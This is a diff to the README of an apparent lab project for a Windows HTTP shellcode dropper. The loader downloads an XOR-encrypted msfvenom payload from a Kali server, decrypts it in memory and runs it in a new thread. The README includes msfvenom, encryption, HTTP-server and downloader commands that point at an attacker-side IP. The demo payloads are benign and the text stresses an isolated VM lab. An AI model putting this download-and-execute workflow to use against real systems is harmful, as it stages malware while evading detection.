@@ -1,32 +1,35 @@
+![Demo](demo.gif)
+
 # WinHTTP Dropper
 
-Windows HTTP Dropper that retrieves XOR encrypted x64 payload from kali python http-server, decrypts it in memory, and executes it in a thread.
+Downloads an XOR-encrypted x64 payload over HTTP, decrypts it in memory, and executes it in a new thread.
 
-The lab uses `notepad.exe` payload.
+The demo uses a benign `notepad.exe` payload.
 
 ## Lab setup
 
-- Windows 10 x64 Virtual Machine
+- Windows 10 x64 VM
 - Visual Studio Build Tools with MSVC and Windows SDK
-- Kali Virtual Machine
-- Python3 Kali
-- MSFvenom Kali
-- Both virtual machines are must be able to reach each other (before running, recheck it via - ping)
+- Kali VM
+- Python3 on Kali
+- MSFvenom on Kali
+- Both VMs are must be able to reach each other (before running, recheck it via - ping)
 
 ## How it works
 
-1. `WinHttpOpen` creates HTTP session.
-2. `WinHttpConnect` connects to the Kali.
+1. `WinHttpOpen` creates an HTTP session.
+2. `WinHttpConnect` connects to the Kali VM.
 3. `WinHttpOpenRequest` creates a `GET` request.
 4. `WinHttpSendRequest` sends the request.
 5. `WinHttpReceiveResponse` receives the response.
 6. `WinHttpQueryHeaders` checks for HTTP status `200`.
 7. `WinHttpReadData` reads the encrypted payload.
 8. The payload is decrypted with XOR key `0x5A`.
-9. `VirtualAlloc` allocates RW memory in order to avoid anomaly.
+9. `VirtualAlloc` allocates RW memory.
 10. `memcpy` copies the payload.
 11. `VirtualProtect` changes the memory to RX.
 12. `CreateThread` starts execution.
+13. The thread handle and memory are released.
 
 ## Build
 
@@ -41,7 +44,7 @@ mkdir -p ~/http-dropper
 cd ~/http-dropper
 ```
 
-Generate `notepad` payload:
+Generate the benign Notepad payload:
 
 ```bash
 msfvenom -p windows/x64/exec CMD=notepad.exe EXITFUNC=thread -f raw -o notepad.bin
@@ -53,18 +56,24 @@ Encrypt it:
 python3 xor_encrypt.py notepad.bin notepad.xor 0x5A
 ```
 
-Start python HTTP server:
+Get the encrypted payload size:
+
+```bash
+stat -c%s notepad.xor
+```
+
+Start the HTTP server:
 
 ```bash
 python3 -m http.server 8050
 ```
 
-## Run the downloader.exe
+## Run the downloader
 
-On the Windows:
+Syntax:
 
 ```powershell
-downloader.exe &lt;kali-ip&gt; &lt;port&gt; &lt;path&gt; &lt;size&gt;
+downloader.exe KALI_IP PORT PAYLOAD_PATH PAYLOAD_SIZE
 ```
 
 Example:
@@ -72,30 +81,30 @@ Example:
 ```powershell
 downloader.exe 192.168.56.107 8050 /notepad.xor 279
 ```
-You must at least change ip address to match your own virtual machine. To check it run the command (see eth0)
- ```bash
-ip a
-```
-If the payload size is different, use the exact size printed on kali.
 
-## Another payload
+Find the Kali IP:
+
+```bash
+ip -4 addr
+```
+
+If the payload size is different, use the exact size printed by `stat`.
+
+## Another benign payload
 
 Example with `calc.exe`:
 
 ```bash
 msfvenom -p windows/x64/exec CMD=calc.exe EXITFUNC=thread -f raw -o calc.bin
 python3 xor_encrypt.py calc.bin calc.xor 0x5A
+stat -c%s calc.xor
 python3 -m http.server 8050
 ```
 
-Run:
+Run it on Windows:
 
 ```powershell
-./downloader.exe 192.168.56.107 8050 /calc.xor ACTUAL_SIZE(calc.xor)
+downloader.exe 192.168.56.107 8050 /calc.xor ACTUAL_SIZE
 ```
 
-Use only known payloads in an isolated Virtual Machine lab!!!!
-
-## Demo
-
-![HTTP Dropper Demo](demo.gif)
+Use only known payloads in an isolated VM lab!
